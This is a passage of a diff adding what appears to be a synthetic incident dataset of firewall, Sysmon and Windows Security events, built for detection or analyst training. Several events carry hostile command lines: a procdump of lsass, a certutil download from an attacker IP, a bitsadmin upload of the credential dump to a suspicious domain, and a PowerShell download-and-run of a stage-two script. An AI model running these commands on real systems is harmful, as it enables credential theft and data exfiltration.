+                         "direction":  "INTERNAL",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.1.42",
+                         "src_port":  55100,
+                         "dst_ip":  "10.0.1.50",
+                         "dst_port":  3389,
+                         "bytes_sent":  94000,
+                         "bytes_received":  48000,
+                         "duration_seconds":  1168,
+                         "rule_matched":  "ALLOW-INTERNAL-RDP",
+                         "session_state":  "ESTABLISHED",
+                         "note":  "RDP from workstation WS-042 (10.0.1.42) to DB server SRV-DB-01 (10.0.1.50) â€” unusual workstation-to-server RDP"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0009-4624-rdp-lateral-srvdb01",
+                                  "relationship_type":  "network_event_for"
+                              },
+                              {
+                                  "related_event_id":  "fw-0002-rdp-inbound-success",
+                                  "relationship_type":  "lateral_pivot_from"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0006-exfil-lsass-dump-https",
+        "timestamp":  "2026-04-19T08:30:55Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "critical",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "104.18.22.45",
+                         "domain":  "cdn-delivery-fast.net"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.1.42",
+                         "src_port":  50445,
+                         "dst_ip":  "104.18.22.45",
+                         "dst_port":  443,
+                         "dst_hostname":  "cdn-delivery-fast.net",
+                         "bytes_sent":  52428800,
+                         "bytes_received":  1024,
+                         "duration_seconds":  38,
+                         "rule_matched":  "ALLOW-OUTBOUND-HTTPS",
+                         "session_state":  "CLOSED",
+                         "domain_age_days":  14,
+                         "ip_reputation":  "SUSPICIOUS",
+                         "note":  "50MB HTTPS upload to newly registered domain â€” high-confidence exfiltration"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0010-evt3-bitsadmin-exfil",
+                                  "relationship_type":  "network_event_for"
+                              },
+                              {
+                                  "related_event_id":  "def-0005-alert-exfil-https",
+                                  "relationship_type":  "network_event_for"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0007-exfil-db-data-https",
+        "timestamp":  "2026-04-19T08:49:15Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "critical",
+        "entities":  {
+                         "host":  "SRV-DB-01",
+                         "ip_source":  "10.0.1.50",
+                         "ip_destination":  "104.18.22.45",
+                         "domain":  "cdn-delivery-fast.net"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.1.50",
+                         "src_port":  51200,
+                         "dst_ip":  "104.18.22.45",
+                         "dst_port":  443,
+                         "dst_hostname":  "cdn-delivery-fast.net",
+                         "bytes_sent":  209715200,
+                         "bytes_received":  1024,
+                         "duration_seconds":  182,
+                         "rule_matched":  "ALLOW-OUTBOUND-HTTPS",
+                         "session_state":  "CLOSED",
+                         "domain_age_days":  14,
+                         "ip_reputation":  "SUSPICIOUS",
+                         "note":  "200MB HTTPS upload from DB server to same suspicious domain â€” finance database exfiltration"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0012-evt3-ps-srvdb01-exfil",
+                                  "relationship_type":  "network_event_for"
+                              },
+                              {
+                                  "related_event_id":  "fw-0006-exfil-lsass-dump-https",
+                                  "relationship_type":  "same_destination_exfil"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0008-dns-exfil-domain",
+        "timestamp":  "2026-04-19T08:30:50Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "high",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "10.0.0.1",
+                         "domain":  "cdn-delivery-fast.net"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "UDP",
+                         "src_ip":  "10.0.1.42",
+                         "src_port":  53412,
+                         "dst_ip":  "10.0.0.1",
+                         "dst_port":  53,
+                         "query_type":  "A",
+                         "query_name":  "cdn-delivery-fast.net",
+                         "resolved_ip":  "104.18.22.45",
+                         "bytes_sent":  68,
+                         "bytes_received":  84,
+                         "duration_seconds":  0,
+                         "note":  "DNS resolution of exfiltration domain â€” first time this domain seen in environment"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "fw-0006-exfil-lsass-dump-https",
+                                  "relationship_type":  "dns_precedes_connection"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0009-rdp-session-closed",
+        "timestamp":  "2026-04-19T09:02:10Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "low",
+        "entities":  {
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "ip_destination":  "10.0.1.42"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "INBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "185.220.101.45",
+                         "src_port":  54823,
+                         "dst_ip":  "10.0.1.42",
+                         "dst_port":  3389,
+                         "bytes_sent":  0,
+                         "bytes_received":  0,
+                         "duration_seconds":  0,
+                         "rule_matched":  "ALLOW-RDP-INBOUND",
+                         "session_state":  "CLOSED",
+                         "note":  "TCP FIN â€” attacker closed the RDP session after completing attack"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "fw-0002-rdp-inbound-success",
+                                  "relationship_type":  "closes_session"
+                              },
+                              {
+                                  "related_event_id":  "ws-0012-4634-logoff-ws042",
+                                  "relationship_type":  "network_event_for"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "fw-0010-noise-browsing-ms",
+        "timestamp":  "2026-04-19T09:00:12Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "low",
+        "entities":  {
+                         "host":  "WS-101",
+                         "ip_source":  "10.0.2.15",
+                         "ip_destination":  "20.112.52.29",
+                         "domain":  "microsoft.com"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.2.15",
+                         "src_port":  52401,
+                         "dst_ip":  "20.112.52.29",
+                         "dst_port":  443,
+                         "dst_hostname":  "microsoft.com",
+                         "bytes_sent":  4096,
+                         "bytes_received":  102400,
+                         "duration_seconds":  12,
+                         "rule_matched":  "ALLOW-OUTBOUND-HTTPS",
+                         "session_state":  "CLOSED",
+                         "note":  "Normal HTTPS browsing â€” user alice.smith accessing Microsoft portal"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    },
+    {
+        "event_id":  "fw-0011-noise-winupdate",
+        "timestamp":  "2026-04-19T08:15:05Z",
+        "source_system":  "Firewall",
+        "event_type":  "network_connection",
+        "severity":  "low",
+        "entities":  {
+                         "host":  "WS-101",
+                         "ip_source":  "10.0.2.15",
+                         "ip_destination":  "13.107.4.52",
+                         "domain":  "windowsupdate.microsoft.com"
+                     },
+        "raw_data":  {
+                         "action":  "ALLOW",
+                         "direction":  "OUTBOUND",
+                         "protocol":  "TCP",
+                         "src_ip":  "10.0.2.15",
+                         "src_port":  49601,
+                         "dst_ip":  "13.107.4.52",
+                         "dst_port":  443,
+                         "dst_hostname":  "windowsupdate.microsoft.com",
+                         "bytes_sent":  8192,
+                         "bytes_received":  52428800,
+                         "duration_seconds":  240,
+                         "rule_matched":  "ALLOW-OUTBOUND-HTTPS",
+                         "session_state":  "CLOSED",
+                         "note":  "Windows Update download â€” large bytes_received is expected and normal here"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0016-noise-svchost-winupdate",
+                                  "relationship_type":  "network_event_for"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0001-evt1-ps-created",
+        "timestamp":  "2026-04-19T08:25:01Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "powershell.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "CommandLine":  "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==",
+                         "ParentImage":  "C:\\Windows\\explorer.exe",
+                         "ParentCommandLine":  "C:\\Windows\\Explorer.EXE",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000001}",
+                         "ParentProcessGuid":  "{aabbcc01-0000-0000-0000-000000000000}",
+                         "User":  "ACME\\svc_backup",
+                         "Hashes":  "MD5=7353F60B1739074EB17C5F4DDDFEEE21,SHA256=DE96A6E69944335375DC1AC238336066",
+                         "IntegrityLevel":  "High"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0004-4688-explorer-spawns-ps",
+                                  "relationship_type":  "same_event_different_source"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0002-evt1-cmd-created",
+        "timestamp":  "2026-04-19T08:25:16Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "cmd.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Windows\\System32\\cmd.exe",
+                         "CommandLine":  "cmd.exe /c whoami \u0026\u0026 net user \u0026\u0026 ipconfig /all",
+                         "ParentImage":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000002}",
+                         "ParentProcessGuid":  "{aabbcc01-1111-0000-0000-000000000001}",
+                         "User":  "ACME\\svc_backup",
+                         "Hashes":  "MD5=AD7B9C14083B52BC532FBA5948342B98,SHA256=17F746D82695FA9B35493B41859D39D7",
+                         "IntegrityLevel":  "High"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0001-evt1-ps-created",
+                                  "relationship_type":  "child_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0003-evt3-ps-c2-callback",
+        "timestamp":  "2026-04-19T08:25:22Z",
+        "source_system":  "Sysmon",
+        "event_type":  "network_connection",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "powershell.exe",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "185.220.101.45"
+                     },
+        "raw_data":  {
+                         "EventID":  3,
+                         "Image":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000001}",
+                         "User":  "ACME\\svc_backup",
+                         "Protocol":  "tcp",
+                         "SourceIp":  "10.0.1.42",
+                         "SourcePort":  49823,
+                         "DestinationIp":  "185.220.101.45",
+                         "DestinationPort":  8080,
+                         "DestinationHostname":  "",
+                         "Initiated":  true
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0001-evt1-ps-created",
+                                  "relationship_type":  "network_by_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0004-evt1-procdump-created",
+        "timestamp":  "2026-04-19T08:27:40Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "procdump64.exe",
+                         "file":  "C:\\Windows\\Temp\\procdump64.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Windows\\Temp\\procdump64.exe",
+                         "CommandLine":  "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+                         "ParentImage":  "C:\\Windows\\System32\\cmd.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000003}",
+                         "ParentProcessGuid":  "{aabbcc01-1111-0000-0000-000000000002}",
+                         "User":  "ACME\\svc_backup",
+                         "Hashes":  "MD5=EF6B9E7E2E6F2E4E3E5E6E7E8E9E0E1E,SHA256=ABCDEF1234567890ABCDEF1234567890ABCDEF1234567890ABCDEF1234567890",
+                         "IntegrityLevel":  "High",
+                         "CurrentDirectory":  "C:\\Windows\\Temp\\"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0002-evt1-cmd-created",
+                                  "relationship_type":  "child_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0005-evt10-lsass-dump",
+        "timestamp":  "2026-04-19T08:27:45Z",
+        "source_system":  "Sysmon",
+        "event_type":  "credential_access",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "procdump64.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  10,
+                         "SourceImage":  "C:\\Windows\\Temp\\procdump64.exe",
+                         "SourceProcessGuid":  "{aabbcc01-1111-0000-0000-000000000003}",
+                         "SourceProcessId":  15394,
+                         "SourceUser":  "ACME\\svc_backup",
+                         "TargetImage":  "C:\\Windows\\System32\\lsass.exe",
+                         "TargetProcessId":  704,
+                         "TargetUser":  "NT AUTHORITY\\SYSTEM",
+                         "GrantedAccess":  "0x1fffff",
+                         "CallTrace":  "C:\\Windows\\SYSTEM32\\ntdll.dll+9f374|C:\\Windows\\System32\\KERNELBASE.dll+37a8b|C:\\Windows\\Temp\\procdump64.exe+1c2a0"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0004-evt1-procdump-created",
+                                  "relationship_type":  "memory_access_by"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0006-evt11-lsass-dmp-written",
+        "timestamp":  "2026-04-19T08:27:52Z",
+        "source_system":  "Sysmon",
+        "event_type":  "file_operation",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "procdump64.exe",
+                         "file":  "C:\\Windows\\Temp\\lsass.dmp"
+                     },
+        "raw_data":  {
+                         "EventID":  11,
+                         "Image":  "C:\\Windows\\Temp\\procdump64.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000003}",
+                         "TargetFilename":  "C:\\Windows\\Temp\\lsass.dmp",
+                         "CreationUtcTime":  "2026-04-19T08:27:52Z",
+                         "User":  "ACME\\svc_backup"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0005-evt10-lsass-dump",
+                                  "relationship_type":  "output_file_of"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0007-evt1-certutil-created",
+        "timestamp":  "2026-04-19T08:29:02Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "certutil.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Windows\\System32\\certutil.exe",
+                         "CommandLine":  "certutil.exe -urlcache -split -f http://185.220.101.45:8080/tool.exe C:\\Windows\\Temp\\tool.exe",
+                         "ParentImage":  "C:\\Windows\\System32\\cmd.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000004}",
+                         "ParentProcessGuid":  "{aabbcc01-1111-0000-0000-000000000002}",
+                         "User":  "ACME\\svc_backup",
+                         "Hashes":  "MD5=3A5E78F5B9A1C5D2E4F6B8C0D2E4F6B8,SHA256=1234567890ABCDEF1234567890ABCDEF1234567890ABCDEF1234567890ABCDEF",
+                         "IntegrityLevel":  "High"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0006-evt11-lsass-dmp-written",
+                                  "relationship_type":  "sequential_execution"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0008-evt3-certutil-download",
+        "timestamp":  "2026-04-19T08:29:04Z",
+        "source_system":  "Sysmon",
+        "event_type":  "network_connection",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "certutil.exe",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "185.220.101.45"
+                     },
+        "raw_data":  {
+                         "EventID":  3,
+                         "Image":  "C:\\Windows\\System32\\certutil.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000004}",
+                         "User":  "ACME\\svc_backup",
+                         "Protocol":  "tcp",
+                         "SourceIp":  "10.0.1.42",
+                         "SourcePort":  50102,
+                         "DestinationIp":  "185.220.101.45",
+                         "DestinationPort":  8080,
+                         "Initiated":  true
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0007-evt1-certutil-created",
+                                  "relationship_type":  "network_by_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0009-evt1-bitsadmin-created",
+        "timestamp":  "2026-04-19T08:30:48Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "bitsadmin.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Windows\\System32\\bitsadmin.exe",
+                         "CommandLine":  "bitsadmin /transfer exfiljob /upload http://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp",
+                         "ParentImage":  "C:\\Windows\\System32\\cmd.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000005}",
+                         "ParentProcessGuid":  "{aabbcc01-1111-0000-0000-000000000002}",
+                         "User":  "ACME\\svc_backup",
+                         "Hashes":  "MD5=B8C0D2E4F6B8C0D2E4F6B8C0D2E4F6B8,SHA256=FEDCBA9876543210FEDCBA9876543210FEDCBA9876543210FEDCBA9876543210",
+                         "IntegrityLevel":  "High"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0006-evt11-lsass-dmp-written",
+                                  "relationship_type":  "exfiltrates_artifact"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0010-evt3-bitsadmin-exfil",
+        "timestamp":  "2026-04-19T08:30:55Z",
+        "source_system":  "Sysmon",
+        "event_type":  "network_connection",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "bitsadmin.exe",
+                         "ip_source":  "10.0.1.42",
+                         "ip_destination":  "104.18.22.45",
+                         "domain":  "cdn-delivery-fast.net"
+                     },
+        "raw_data":  {
+                         "EventID":  3,
+                         "Image":  "C:\\Windows\\System32\\bitsadmin.exe",
+                         "ProcessGuid":  "{aabbcc01-1111-0000-0000-000000000005}",
+                         "User":  "ACME\\svc_backup",
+                         "Protocol":  "tcp",
+                         "SourceIp":  "10.0.1.42",
+                         "SourcePort":  50445,
+                         "DestinationIp":  "104.18.22.45",
+                         "DestinationPort":  443,
+                         "DestinationHostname":  "cdn-delivery-fast.net",
+                         "Initiated":  true
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0009-evt1-bitsadmin-created",
+                                  "relationship_type":  "network_by_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0011-evt1-ps-srvdb01",
+        "timestamp":  "2026-04-19T08:46:08Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "process":  "powershell.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "CommandLine":  "powershell.exe -NoP -NonI -Exec Bypass -C \"Invoke-WebRequest -Uri http://cdn-delivery-fast.net/stage2.ps1 -OutFile C:\\Temp\\s2.ps1; .\\s2.ps1\"",
+                         "ParentImage":  "C:\\Windows\\explorer.exe",
+                         "ProcessGuid":  "{aabbcc02-2222-0000-0000-000000000001}",
+                         "ParentProcessGuid":  "{aabbcc02-0000-0000-0000-000000000000}",
+                         "User":  "ACME\\svc_backup",
+                         "Hashes":  "MD5=7353F60B1739074EB17C5F4DDDFEEE21,SHA256=DE96A6E69944335375DC1AC238336066",
+                         "IntegrityLevel":  "High"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0009-4624-rdp-lateral-srvdb01",
+                                  "relationship_type":  "follows_logon"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0012-evt3-ps-srvdb01-exfil",
+        "timestamp":  "2026-04-19T08:46:14Z",
+        "source_system":  "Sysmon",
+        "event_type":  "network_connection",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "process":  "powershell.exe",
+                         "ip_source":  "10.0.1.50",
+                         "ip_destination":  "104.18.22.45",
+                         "domain":  "cdn-delivery-fast.net"
+                     },
+        "raw_data":  {
+                         "EventID":  3,
+                         "Image":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "ProcessGuid":  "{aabbcc02-2222-0000-0000-000000000001}",
+                         "User":  "ACME\\svc_backup",
+                         "Protocol":  "tcp",
+                         "SourceIp":  "10.0.1.50",
+                         "SourcePort":  51200,
+                         "DestinationIp":  "104.18.22.45",
+                         "DestinationPort":  443,
+                         "DestinationHostname":  "cdn-delivery-fast.net",
+                         "Initiated":  true
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0011-evt1-ps-srvdb01",
+                                  "relationship_type":  "network_by_process"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0013-evt10-lsass-srvdb01",
+        "timestamp":  "2026-04-19T08:47:30Z",
+        "source_system":  "Sysmon",
+        "event_type":  "credential_access",
+        "severity":  "critical",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "process":  "powershell.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  10,
+                         "SourceImage":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "SourceProcessGuid":  "{aabbcc02-2222-0000-0000-000000000001}",
+                         "SourceProcessId":  7048,
+                         "SourceUser":  "ACME\\svc_backup",
+                         "TargetImage":  "C:\\Windows\\System32\\lsass.exe",
+                         "TargetProcessId":  688,
+                         "TargetUser":  "NT AUTHORITY\\SYSTEM",
+                         "GrantedAccess":  "0x1010",
+                         "CallTrace":  "C:\\Windows\\SYSTEM32\\ntdll.dll+9f374|C:\\Windows\\SYSTEM32\\KERNELBASE.dll+37a8b|UNKNOWN(0000000000000000)"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "sys-0011-evt1-ps-srvdb01",
+                                  "relationship_type":  "memory_access_by"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0014-evt11-staging-zip",
+        "timestamp":  "2026-04-19T08:49:01Z",
+        "source_system":  "Sysmon",
+        "event_type":  "file_operation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "SRV-DB-01",
+                         "process":  "powershell.exe",
+                         "file":  "C:\\Windows\\Temp\\staging\\data.zip"
+                     },
+        "raw_data":  {
+                         "EventID":  11,
+                         "Image":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "ProcessGuid":  "{aabbcc02-2222-0000-0000-000000000001}",
+                         "TargetFilename":  "C:\\Windows\\Temp\\staging\\data.zip",
+                         "CreationUtcTime":  "2026-04-19T08:49:01Z",
+                         "User":  "ACME\\svc_backup"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0011-4688-xcopy-data-stage",
+                                  "relationship_type":  "archive_of_staged_data"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "sys-0015-noise-edge-browse",
+        "timestamp":  "2026-04-19T09:01:30Z",
+        "source_system":  "Sysmon",
+        "event_type":  "process_creation",
+        "severity":  "low",
+        "entities":  {
+                         "user":  "alice.smith",
+                         "host":  "WS-101",
+                         "process":  "msedge.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  1,
+                         "Image":  "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+                         "CommandLine":  "\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --no-startup-window",
+                         "ParentImage":  "C:\\Windows\\explorer.exe",
+                         "ProcessGuid":  "{ccddee03-3333-0000-0000-000000000001}",
+                         "User":  "ACME\\alice.smith",
+                         "Hashes":  "MD5=F1E2D3C4B5A6978869504132140A2B3C,SHA256=A1B2C3D4E5F60718293A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B3C4D5",
+                         "IntegrityLevel":  "Medium"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    },
+    {
+        "event_id":  "sys-0016-noise-svchost-winupdate",
+        "timestamp":  "2026-04-19T08:15:00Z",
+        "source_system":  "Sysmon",
+        "event_type":  "network_connection",
+        "severity":  "low",
+        "entities":  {
+                         "host":  "WS-101",
+                         "process":  "svchost.exe",
+                         "ip_source":  "10.0.2.15",
+                         "ip_destination":  "13.107.4.52",
+                         "domain":  "windowsupdate.microsoft.com"
+                     },
+        "raw_data":  {
+                         "EventID":  3,
+                         "Image":  "C:\\Windows\\System32\\svchost.exe",
+                         "User":  "NT AUTHORITY\\SYSTEM",
+                         "Protocol":  "tcp",
+                         "SourceIp":  "10.0.2.15",
+                         "SourcePort":  49601,
+                         "DestinationIp":  "13.107.4.52",
+                         "DestinationPort":  443,
+                         "DestinationHostname":  "windowsupdate.microsoft.com",
+                         "Initiated":  true
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    },
+    {
+        "event_id":  "ws-0001-4625-fail1",
+        "timestamp":  "2026-04-19T08:20:44Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "medium",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4625,
+                         "LogonType":  10,
+                         "SubjectUserName":  "svc_backup",
+                         "WorkstationName":  "WS-042",
+                         "IpAddress":  "185.220.101.45",
+                         "FailureReason":  "%%2313",
+                         "LogonProcessName":  "NtLmSsp",
+                         "AuthenticationPackageName":  "NTLM"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+
+                          ]
+    },
+    {
+        "event_id":  "ws-0002-4625-fail2",
+        "timestamp":  "2026-04-19T08:21:57Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "medium",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4625,
+                         "LogonType":  10,
+                         "SubjectUserName":  "svc_backup",
+                         "WorkstationName":  "WS-042",
+                         "IpAddress":  "185.220.101.45",
+                         "FailureReason":  "%%2313",
+                         "LogonProcessName":  "NtLmSsp",
+                         "AuthenticationPackageName":  "NTLM"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0001-4625-fail1",
+                                  "relationship_type":  "repeated_failure"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0003-4624-rdp-initial",
+        "timestamp":  "2026-04-19T08:23:11Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "authentication",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "ip_source":  "185.220.101.45",
+                         "domain":  "ACME"
+                     },
+        "raw_data":  {
+                         "EventID":  4624,
+                         "LogonType":  10,
+                         "SubjectUserName":  "svc_backup",
+                         "WorkstationName":  "WS-042",
+                         "IpAddress":  "185.220.101.45",
+                         "LogonProcessName":  "NtLmSsp",
+                         "AuthenticationPackageName":  "NTLM",
+                         "LogonGuid":  "{00000000-0000-0000-0000-000000000000}"
+                     },
+        "tags":  [
+
+                 ],
+        "relationships":  [
+                              {
+                                  "related_event_id":  "ws-0002-4625-fail2",
+                                  "relationship_type":  "succeeded_after_failures"
+                              }
+                          ]
+    },
+    {
+        "event_id":  "ws-0004-4688-explorer-spawns-ps",
+        "timestamp":  "2026-04-19T08:25:03Z",
+        "source_system":  "WindowsSecurity",
+        "event_type":  "process_creation",
+        "severity":  "high",
+        "entities":  {
+                         "user":  "svc_backup",
+                         "host":  "WS-042",
+                         "process":  "powershell.exe"
+                     },
+        "raw_data":  {
+                         "EventID":  4688,
+                         "SubjectUserName":  "svc_backup",
+                         "NewProcessName":  "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                         "ParentProcessName":  "C:\\Windows\\explorer.exe",
